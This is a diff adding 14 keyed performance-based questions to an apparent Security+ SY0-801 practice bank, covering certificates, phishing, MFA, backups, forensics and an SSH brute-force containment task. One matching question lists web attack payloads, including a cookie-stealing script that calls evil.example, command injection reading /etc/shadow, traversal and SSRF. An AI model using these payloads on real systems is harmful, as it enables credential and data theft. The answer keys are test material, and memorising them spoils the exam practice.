@@ -4,7 +4,7 @@
 
 How they were checked: every question passed the site's content rules (four options, no answer that stands out by length or wording, no near-copy of an SY0-701 question or of another SY0-801 question). Independent reviewers then answered all 243 without the answer keys and agreed with every key. Ten pilot questions and 17 of the newer ones were revised after that review, to fix one technical error, one unclear stem and one repeated topic, and to remove answers that were too easy to spot.
 
-Every objective has questions except 2.6, the AI objective added in SY0-801, which waits for Professor Messer's lessons. Within the other objectives, topics that are new in SY0-801 and not yet taught in any listed video are left for later. The bank is not on cert900.com.
+Every objective has questions except 2.6, the AI objective added in SY0-801, which waits for Professor Messer's lessons. Within the other objectives, topics that are new in SY0-801 and not yet taught in any listed video are left for later. The bank has been live on cert900.com since December 14, 2026.
 
 ## Domain 1: General Security Concepts
 
@@ -3182,3 +3182,163 @@ An employee gets a call from someone who says he works for the company's IT help
 **Explanation:** Caller ID can be spoofed, and a legitimate help desk does not need a user's one-time code, so she should refuse, verify the request by calling the help desk at its published number, and report the attempt. Trusting the matching caller ID is the mistake the attacker counts on, because the number shown on the screen is easy to fake.
 
 Video: [Impersonation](https://www.professormesser.com/security-plus/sy0-701/sy0-701-video/impersonation-sy0-701/) (SY0-701 stand-in)
+
+## Performance-based questions
+
+14 PBQs written for SY0-801, not copied from SY0-701. The timed exam uses 60 multiple-choice questions and 4 PBQs, the same mix as SY0-701. Where SY0-801 changed a process or its terms (incident response, social engineering, MFA methods, agreement types), the PBQs use the SY0-801 version.
+
+How they were checked: an independent reviewer solved all of them without the answer keys and agreed with every key. Their review led to three changes. The social engineering and MFA PBQs were rebuilt on SY0-801 terms, and the BPA distractor was replaced with SLO. The terminal PBQ was rewritten so the log timeline is consistent, the firewall rule goes ahead of the SSH allow rule, sudo is required, and the attacker's open session is ended and the account locked. All 14 PBQs were opened in the PBQ lab at phone and desktop widths.
+
+### PBQ 1: Choose the certificate feature (match, topic certificates)
+
+A PKI administrator is working through five certificate requests from application teams. Match each request to the certificate type or service that meets it. Not all options will be used.
+
+- One certificate must cover shop.example.com, api.example.com, and any other first-level subdomain of example.com added later: **Wildcard certificate**
+- One certificate must cover both example.com and example.net: **Subject alternative name (SAN)**
+- Clients should receive the certificate's revocation status from the web server during the TLS handshake: **OCSP stapling**
+- A team has generated a key pair and needs a public CA to issue a certificate without the private key leaving its server: **Certificate signing request (CSR)**
+- A lab server needs TLS for internal testing only, and no CA should be involved: **Self-signed certificate**
+
+Options: Wildcard certificate, Subject alternative name (SAN), OCSP stapling, Certificate signing request (CSR), Certificate revocation list (CRL), Self-signed certificate, Key escrow.
+
+### PBQ 2: Take the change through approval (order, topic change-management)
+
+A systems team needs to replace the firewall rule set on a production cluster. Put the change management steps in the order the team should complete them.
+
+1. Submit a change request that describes the change and its purpose
+2. Complete an impact analysis and write a backout plan
+3. Obtain approval from the change advisory board
+4. Implement the change during the scheduled maintenance window
+5. Verify the result and update the network diagrams and documentation
+
+### PBQ 3: Name the social engineering technique (match, topic phishing)
+
+The security awareness team is classifying five incidents that employees reported this quarter. Match each report to the technique the attacker used. Not all techniques will be used.
+
+- A text message says a parcel is held at customs and links to a page that asks for a card number: **Smishing**
+- A caller who says he works on the bank's fraud team asks the employee to read back a one-time code: **Vishing**
+- A poster in the break room has a QR code that opens a fake benefits sign-in page: **Quishing**
+- An email written for the CFO, naming a pending acquisition, asks her to sign in to a fake board portal: **Whaling**
+- A video call shows what looks and sounds like the CEO ordering an urgent transfer, but the CEO never joined the call: **Deepfake**
+
+Options: Smishing, Vishing, Quishing, Whaling, Deepfake, Watering hole attack.
+
+### PBQ 4: Spot the compromised hosts (hotspot, topic indicators-of-compromise)
+
+A SOC analyst is reviewing a summary of overnight activity for five internal hosts. Two of them show indicators of compromise that justify isolating them now.
+
+Select the TWO hosts that show indicators of compromise.
+
+Correct: **HR-PC-07, DEV-PC-12**. Other nodes: Edge firewall, Core switch, FILE-01 (Backup job completed), PRN-02 (Toner low), WEB-01 (CPU 70% at peak hours).
+
+### PBQ 5: Read the attack in the web log (match, topic application-attacks)
+
+A web application firewall flagged five requests in the access log of a customer portal. Match each request to the attack it attempts. Not all attacks will be used.
+
+- GET /search?q=' OR 1=1--: **SQL injection**
+- GET /comment?text=<script>fetch('https://evil.example/?c='+document.cookie)</script>: **Cross-site scripting**
+- GET /download?file=../../../../etc/passwd: **Directory traversal**
+- GET /tools/ping?host=10.0.0.5;cat /etc/shadow: **Command injection**
+- GET /preview?url=http://169.254.169.254/latest/meta-data/: **Server-side request forgery**
+
+Options: SQL injection, Cross-site scripting, Directory traversal, Command injection, Server-side request forgery, Replay attack, Cross-site request forgery.
+
+### PBQ 6: Replace the insecure protocols (config, topic secure-protocols)
+
+An audit found cleartext protocols in use across the company. Select the secure protocol the new service policy requires for each use.
+
+Panel: Service Policy · Approved Protocols
+
+- Remote administration of Linux servers: **SSH**
+- File transfers to a business partner: **SFTP**
+- Directory queries from applications: **LDAPS**
+- Network device monitoring: **SNMPv3 with authentication and encryption**
+- Email retrieval by mobile clients: **IMAPS**
+
+### PBQ 7: Isolate the plant floor systems (hotspot, topic other-infrastructure-concepts)
+
+A manufacturer's industrial control systems share a flat network with its office systems. The security team is moving the industrial systems to their own isolated segment.
+
+Select the THREE systems that belong on the isolated industrial control segment.
+
+Correct: **PLC, HMI panel, SCADA server**. Other nodes: Edge firewall, Core switch, Finance PC, Mail server, Office printer.
+
+### PBQ 8: Match the recovery requirement (match, topic resiliency)
+
+A continuity planner is choosing recovery options for five requirements from the business impact analysis. Match each requirement to the option that meets it. Not all options will be used.
+
+- Operations must resume within minutes of losing the primary data center: **Hot site**
+- The lowest-cost site: space and power only, with equipment brought in after a disaster: **Cold site**
+- A restore should need only the last full backup and the single most recent backup taken since it: **Differential backup**
+- Each nightly job copies only the data that changed since the previous night's job: **Incremental backup**
+- Capture a virtual machine's state immediately before a risky upgrade so it can be rolled back: **Snapshot**
+
+Options: Hot site, Warm site, Cold site, Full backup, Incremental backup, Differential backup, Snapshot.
+
+### PBQ 9: Secure the staff and guest Wi-Fi (config, topic wireless-security-settings)
+
+A branch office's wireless controller still has its installation defaults. Configure it so staff authenticate individually and guests reach only the internet.
+
+Panel: Wireless Controller · Security
+
+- Staff SSID security mode: **WPA3-Enterprise**
+- Staff authentication: **802.1X with a RADIUS server**
+- Guest network placement: **Separate VLAN with internet-only access**
+- Client isolation on the guest SSID: **On (starts off)**
+- Wi-Fi Protected Setup (WPS): **Off (starts on)**
+
+### PBQ 10: Contain the brute-force login (terminal, topic log-data)
+
+The SIEM raised an alert for repeated SSH logins against a public web server. You have a shell on the server as a sudo user. Confirm what happened in the authentication log, cut the attacker off, and lock the compromised account.
+
+1. Show the last 20 lines of the authentication log, /var/log/auth.log. Example answer: `tail -n 20 /var/log/auth.log`
+2. Count the lines in /var/log/auth.log that mention 198.51.100.23. Example answer: `grep -c 198.51.100.23 /var/log/auth.log`
+3. Block new connections from 198.51.100.23 with ufw, placing the rule ahead of the existing rule that allows SSH. Example answer: `sudo ufw insert 1 deny from 198.51.100.23`
+4. Blocking new connections does not end the session that is already open. End it by stopping sshd process 4410. Example answer: `sudo kill 4410`
+5. Lock the admin account so the guessed password can no longer be used. Example answer: `sudo passwd -l admin`
+
+### PBQ 11: Handle the laptop evidence in order (order, topic digital-forensics)
+
+Investigators are seizing a powered-on laptop that was used in an insider data theft. Put the steps in the order that preserves the evidence and keeps it admissible.
+
+1. Photograph the scene and record what is on the screen
+2. Capture the contents of memory
+3. Create a bit-for-bit image of the drive through a write blocker
+4. Hash the image and record it on the chain of custody form
+5. Analyze a verified copy of the image
+6. Write the report of findings
+
+### PBQ 12: Classify the MFA methods (match, topic multifactor-authentication)
+
+An identity team is documenting the second factors its sign-in service accepts. Match each method to its type.
+
+- A FIDO2 security key that plugs into the laptop's USB port: **Hard token**
+- An authenticator app installed on the user's phone: **Soft token**
+- A fingerprint reader built into the laptop: **Biometrics**
+- A single-use code sent to the user's phone number by text message: **One-time password (OTP) by SMS**
+- One of ten printed codes issued for use when the user's phone is lost: **Backup code**
+
+Options: Hard token, Soft token, Biometrics, One-time password (OTP) by SMS, Backup code.
+
+### PBQ 13: Choose the agreement (match, topic agreement-types)
+
+A vendor manager is assembling the paperwork for several partner relationships. Match each need to the agreement that covers it. Not all agreements will be used.
+
+- A contract term stating the uptime a hosting provider guarantees and the service credits owed if it falls short: **SLA**
+- Defines the deliverables, schedule, and cost of one penetration test: **SOW**
+- Stops a consultant from disclosing what they learn during an assessment: **NDA**
+- Sets the general legal terms for all future projects between a company and a vendor: **MSA**
+- Records two agencies' shared intent to cooperate, without binding obligations: **MOU**
+
+Options: SLA, MOU, MSA, SOW, NDA, SLO, MOA.
+
+### PBQ 14: Pick the risk response (match, topic risk-management-strategies)
+
+A risk committee is recording its decision for four entries in the risk register. Match each decision to the risk response strategy it represents.
+
+- Buy cyber insurance to cover the cost of recovering from ransomware: **Transfer**
+- Retire a legacy file-sharing service that cannot be secured: **Avoid**
+- Deploy EDR on every endpoint to reduce the chance of malware spreading: **Mitigate**
+- Document a low-impact risk and have the risk owner sign off without further action: **Accept**
+
+Options: Transfer, Accept, Avoid, Mitigate.
